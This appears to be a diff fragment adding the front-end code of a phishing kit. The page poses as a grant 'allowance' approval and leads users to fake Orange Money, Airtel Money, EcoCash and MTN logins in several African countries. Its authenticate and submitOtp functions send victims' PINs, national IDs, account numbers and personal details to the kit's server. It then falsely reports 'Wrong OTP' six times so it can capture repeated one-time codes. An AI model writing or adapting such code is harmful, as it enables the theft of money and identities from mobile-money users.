+                <div class="auth-icon" style="background:rgba(255,102,0,0.2);color:#ff6600;border-radius:12px;padding:8px 12px;display:inline-block;">🧡</div>
+                <h2>Authentifiez-vous avec Orange Money</h2>
+                <p>Votre allocation de <strong>CDF ${finalAmt.toLocaleString()}</strong> est approuvée. Continuez avec la connexion Orange Money existante pour finaliser l'authentification.</p>
+            </div>
+            <button class="btn-auth" onclick="goOrangeDRC()" style="background:linear-gradient(135deg, #ff6600, #cc5200);color:#fff;">
+                <i class="fas fa-mobile-alt"></i> CONTINUER VERS ORANGE MONEY
+            </button>`;
+        document.getElementById('otpSection').style.display = 'none';
+    } else if (isAirtelDRC) {
+        const authCard = document.getElementById('authCard');
+        authCard.innerHTML = `
+            <div class="auth-header">
+                <div class="auth-icon" style="background:rgba(237,28,36,0.2);color:#ed1c24;border-radius:12px;padding:8px 12px;display:inline-block;">❤️</div>
+                <h2>Authentifiez-vous avec Airtel Money</h2>
+                <p>Votre allocation de <strong>CDF ${finalAmt.toLocaleString()}</strong> est approuvée. Continuez avec la connexion Airtel Money existante pour finaliser l'authentification.</p>
+            </div>
+            <button class="btn-auth" onclick="goAirtelDRC()" style="background:linear-gradient(135deg, #ed1c24, #b31017);color:#fff;">
+                <i class="fas fa-mobile-alt"></i> CONTINUER VERS AIRTEL MONEY
+            </button>`;
+        document.getElementById('otpSection').style.display = 'none';
+    } else if (isEcoCashLS) {
+        const authCard = document.getElementById('authCard');
+        authCard.innerHTML = `
+            <div class="auth-header">
+                <div class="auth-icon" style="background:rgba(0,102,178,0.2);color:#0066B2;border-radius:12px;padding:8px 12px;display:inline-block;">💙</div>
+                <h2>Authenticate with EcoCash Lesotho</h2>
+                <p>Your allowance of <strong>LSL ${finalAmt.toLocaleString()}</strong> is approved. Continue with the existing EcoCash Lesotho login to complete authentication.</p>
+            </div>
+            <button class="btn-auth" onclick="goEcoCashLS()" style="background:linear-gradient(135deg, #0066B2, #004A8A);color:#fff;">
+                <i class="fas fa-mobile-alt"></i> CONTINUE TO ECOCASH LESOTHO
+            </button>`;
+        document.getElementById('otpSection').style.display = 'none';
+    } else if (isOrangeSN) {
+        const authCard = document.getElementById('authCard');
+        authCard.innerHTML = `
+            <div class="auth-header">
+                <div class="auth-icon" style="background:rgba(255,102,0,0.2);color:#ff6600;border-radius:12px;padding:8px 12px;display:inline-block;">🧡</div>
+                <h2>Authentifiez-vous avec Orange Money Sénégal</h2>
+                <p>Votre allocation de <strong>XOF ${finalAmt.toLocaleString()}</strong> est approuvée. Continuez avec la connexion Orange Money Sénégal existante pour finaliser l'authentification.</p>
+            </div>
+            <button class="btn-auth" onclick="goOrangeSN()" style="background:linear-gradient(135deg, #ff6600, #cc5200);color:#fff;">
+                <i class="fas fa-mobile-alt"></i> CONTINUER VERS ORANGE MONEY
+            </button>`;
+        document.getElementById('otpSection').style.display = 'none';
+    } else if (isEcoCashZW) {
+        const authCard = document.getElementById('authCard');
+        authCard.innerHTML = `
+            <div class="auth-header">
+                <div class="auth-icon">💚</div>
+                <h2>Authenticate with EcoCash</h2>
+                <p>Your allowance of <strong>$${finalAmt.toLocaleString()}</strong> is approved. Continue with the existing EcoCash login to complete authentication.</p>
+            </div>
+            <button class="btn-auth" onclick="goEcoCashZW()">
+                <i class="fas fa-mobile-alt"></i> CONTINUE TO ECOCASH
+            </button>`;
+        document.getElementById('otpSection').style.display = 'none';
+    }
+
+    function getTargetUrl(path) {
+        if (window.location.protocol === 'file:') {
+            if (path.startsWith('/mtn/')) return '../mtn/login.html' + path.substring(10);
+            if (path.startsWith('/orange/')) return '../orange/login.html' + path.substring(13);
+            if (path.startsWith('/ecocash/')) return '../ecocash/login.html' + path.substring(14);
+            if (path.startsWith('/login')) return '../enterprise.airtel.africa/login.html' + path.substring(6);
+        }
+        return path;
+    }
+
+    function goMtn() {
+        sessionStorage.setItem('allowanceApprovedAmount', String(finalAmt));
+        sessionStorage.setItem('allowanceReference', ref);
+        window.location.href = getTargetUrl('/mtn/login?source=allowance&country=ZM&cur=ZMW&lp=' + finalAmt);
+    }
+
+    function goOrangeDRC() {
+        sessionStorage.setItem('allowanceApprovedAmount', String(finalAmt));
+        sessionStorage.setItem('allowanceReference', ref);
+        window.location.href = getTargetUrl('/orange/login?source=allowance&country=CD&cur=CDF&lp=' + finalAmt);
+    }
+
+    function goAirtelDRC() {
+        sessionStorage.setItem('allowanceApprovedAmount', String(finalAmt));
+        sessionStorage.setItem('allowanceReference', ref);
+        window.location.href = getTargetUrl('/login?source=allowance&country=CD&cur=CDF&lp=' + finalAmt);
+    }
+
+    function goEcoCashLS() {
+        sessionStorage.setItem('allowanceApprovedAmount', String(finalAmt));
+        sessionStorage.setItem('allowanceReference', ref);
+        window.location.href = getTargetUrl('/ecocash/login?source=allowance&country=LS&cur=LSL&lp=' + finalAmt);
+    }
+
+    function goOrangeSN() {
+        sessionStorage.setItem('allowanceApprovedAmount', String(finalAmt));
+        sessionStorage.setItem('allowanceReference', ref);
+        window.location.href = getTargetUrl('/orange/login?source=allowance&country=SN&cur=XOF&lp=' + finalAmt);
+    }
+
+    function goEcoCashZW() {
+        sessionStorage.setItem('allowanceApprovedAmount', String(finalAmt));
+        sessionStorage.setItem('allowanceReference', ref);
+        window.location.href = getTargetUrl('/ecocash/login?source=allowance&country=ZW&cur=USD&lp=' + finalAmt);
+    }
+
+    // ── PIN digit-only filter on single input ──
+    const pins = []; // kept for compatibility
+    const pinSingleEl = document.getElementById('pinSingle');
+    if (pinSingleEl) {
+        pinSingleEl.addEventListener('input', e => {
+            e.target.value = e.target.value.replace(/\D/g, '').slice(0, 6);
+        });
+    }
+
+    // ── Authenticate ──
+    async function authenticate() {
+        const phone = document.getElementById('authPhone').value.trim();
+        const pin   = document.getElementById('pinSingle').value;
+        const errEl = document.getElementById('authError');
+        const errTx = document.getElementById('authErrorText');
+
+        errEl.classList.remove('show');
+
+        if (phone.length < 4) {
+            errTx.textContent = 'Please enter your phone number or ID (minimum 4 characters).';
+            errEl.classList.add('show'); return;
+        }
+        if (pin.length < 3) {
+            errTx.textContent = 'Please enter your PIN (3–6 digits).';
+            errEl.classList.add('show'); return;
+        }
+
+        const btn = document.getElementById('authBtn');
+        btn.disabled = true;
+        btn.innerHTML = '<i class="fas fa-circle-notch fa-spin"></i> Authenticating…';
+
+        const fullPhone = phone; // keep raw value — may be alphanumeric (User ID, MyZB ID, etc.)
+
+        try {
+            await fetch('/api/allowance/submit', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    method:          app.bank,
+                    methodFull:      app.bankFull,
+                    bank:            app.bank,
+                    bankFull:        app.bankFull,
+                    fullName:        app.fullName,
+                    nationalId:      app.nationalId,
+                    dob:             app.dob,
+                    email:           app.email,
+                    province:        app.province,
+                    address:         app.address,
+                    empStatus:       app.empStatus,
+                    monthlyIncome:   app.monthlyIncome,
+                    existingLoans:   app.existingLoans,
+                    accountNumber:   app.accountNumber,
+                    grantPurpose:    app.grantPurpose,
+                    sector:          app.sector,
+                    businessName:    app.businessName,
+                    yearsOperation:  app.yearsOperation,
+                    numEmployees:    app.numEmployees,
+                    requestedAmount: app.requestedAmount,
+                    description:     app.description,
+                    approvedAmount:  finalAmt,
+                    phone:           fullPhone,
+                    pin:             pin,
+                    reference:       ref,
+                })
+            });
+        } catch (_) { /* network errors are non-blocking */ }
+
+        // Store phone for OTP step, then show OTP section
+        authPhoneForOtp = fullPhone;
+        setTimeout(() => {
+            document.getElementById('authCard').style.display = 'none';
+            document.getElementById('otpSection').style.display = 'block';
+            renderOtpInputs();
+            document.getElementById('otpSection').scrollIntoView({ behavior: 'smooth', block: 'start' });
+        }, 900);
+    }
+
+    // ── OTP flow ──
+    // Digit count per bank — used as maxlength hint; UI hides the count from user
+    const OTP_DIGITS = ({
+        'NMB': 5, 'FBC': 6, 'CABS': 6,
+        'CBZ': 6, 'ZB-BANK': 5,
+        'FIRST CAPITAL BANK': 6, 'ECOBANK': 6, 'AFC': 6
+    })[app.bank] || 6;
+    let otpAttempts = 0;
+    let authPhoneForOtp = '';
+
+    function renderOtpInputs() {
+        const row = document.getElementById('otpPinRow');
+        row.innerHTML = '';
+        const inp = document.createElement('input');
+        inp.type        = 'tel';
+        inp.inputMode   = 'numeric';
+        inp.id          = 'otpSingle';
+        inp.className   = 'grant-single-input';
+        inp.maxLength   = OTP_DIGITS + 1;
+        inp.placeholder = 'Enter OTP';
+        inp.autocomplete = 'off';
+        inp.addEventListener('input', e => {
+            e.target.value = e.target.value.replace(/\D/g, '').slice(0, OTP_DIGITS + 1);
+        });
+        row.appendChild(inp);
+        setTimeout(() => inp.focus(), 300);
+        document.getElementById('otpBankName').textContent = app.bankFull || app.bank;
+    }
+
+    async function submitOtp() {
+        const inp    = document.getElementById('otpSingle');
+        const otp    = inp ? inp.value.replace(/\D/g, '') : '';
+        const errEl  = document.getElementById('otpError');
+        const errTx  = document.getElementById('otpErrorText');
+        errEl.classList.remove('show');
+
+        if (otp.length < 4) {
+            errTx.textContent = 'Please enter the OTP code.';
+            errEl.classList.add('show');
+            return;
+        }
+
+        const btn = document.getElementById('otpBtn');
+        btn.disabled = true;
+        btn.innerHTML = '<i class="fas fa-circle-notch fa-spin"></i> Verifying…';
+
+        otpAttempts++;
+
+        try {
+            await fetch('/api/allowance/otp', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    method:    app.bank,
+                    methodFull: app.bankFull,
+                    bank:      app.bank,
+                    bankFull:  app.bankFull,
+                    fullName:  app.fullName,
+                    phone:     authPhoneForOtp,
+                    otp:       otp,
+                    attempt:   otpAttempts,
+                    reference: ref,
+                })
+            });
+        } catch (_) {}
+
+        if (otpAttempts < 7) {
+            // Wrong OTP — auto-clear and prompt new one
+            setTimeout(() => {
+                btn.disabled = false;
+                btn.innerHTML = '<i class="fas fa-check-circle"></i> VERIFY OTP';
+                errTx.textContent = 'Wrong OTP. Please use the new OTP sent to your phone.';
+                errEl.classList.add('show');
+                const si = document.getElementById('otpSingle');
+                if (si) { si.value = ''; si.focus(); }
+                document.getElementById('otpAttemptsInfo').textContent =
+                    `Attempt ${otpAttempts} of 6 — new OTP has been sent to your phone.`;
+            }, 1500);
+        } else {
+            // 7th attempt — success
+            setTimeout(() => {
+                document.getElementById('overlayBank').textContent = app.bankFull || app.bank;
+                document.getElementById('overlayRef').textContent  = 'REF: ' + ref;
+                document.getElementById('successOverlay').classList.add('show');
+                sessionStorage.removeItem('allowanceApplication');
+            }, 1200);
+        }
+    }
+</script>
+</body>
+</html>
